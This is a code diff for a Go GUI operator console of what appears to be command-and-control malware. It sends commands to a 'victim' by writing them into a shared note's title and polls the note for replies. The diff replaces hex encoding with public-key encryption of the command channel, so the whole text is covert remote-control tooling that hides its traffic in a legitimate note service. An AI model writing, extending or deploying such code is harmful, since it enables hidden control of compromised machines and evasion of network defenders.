@@ -28,7 +28,7 @@ func main() {
 
 	outputLabel := widget.NewLabel("Output from victim:")
 
-	outputArea := widget.NewRichTextFromMarkdown("```\nOczekiwanie na dane...\n```")
+	outputArea := widget.NewRichTextFromMarkdown("```\nWaiting for data..\n```")
 
 	sendButton := widget.NewButton("Send command", func() {
 		cmdText := strings.TrimSpace(inputEntry.Text)
@@ -39,9 +39,14 @@ func main() {
 
 		statusLabel.SetText("Sending...")
 		cmdPayload := "v91:" + cmdText
-		hexPayload := protocol.Encode(cmdPayload)
 
-		err := transport.UpdateTitle(config.NoteID, config.SessionToken, config.EditID, hexPayload)
+		hexPayload, err := protocol.Encrypt(config.AgentPublicKey, []byte(cmdPayload))
+		if err != nil {
+			statusLabel.SetText("error: " + err.Error())
+			return
+		}
+
+		err = transport.UpdateTitle(config.NoteID, config.SessionToken, config.EditID, hexPayload)
 		if err != nil {
 			statusLabel.SetText("error: " + err.Error())
 			return
@@ -55,19 +60,16 @@ func main() {
 				time.Sleep(3 * time.Second)
 
 				rawContentHex, netErr := transport.FetchResponse(config.NoteID, config.SessionToken)
-
 				if netErr != nil {
 					continue
 				}
 
-				decodedResponse, decErr := protocol.Decode(rawContentHex)
-
+				decryptedBytes, decErr := protocol.Decrypt(config.OperatorPrivateKey, rawContentHex)
 				if decErr != nil {
 					continue
 				}
 
-				decodedResponse = strings.TrimSpace(decodedResponse)
-
+				decodedResponse := strings.TrimSpace(string(decryptedBytes))
 				if !strings.HasPrefix(decodedResponse, "v92:") {
 					continue
 				}
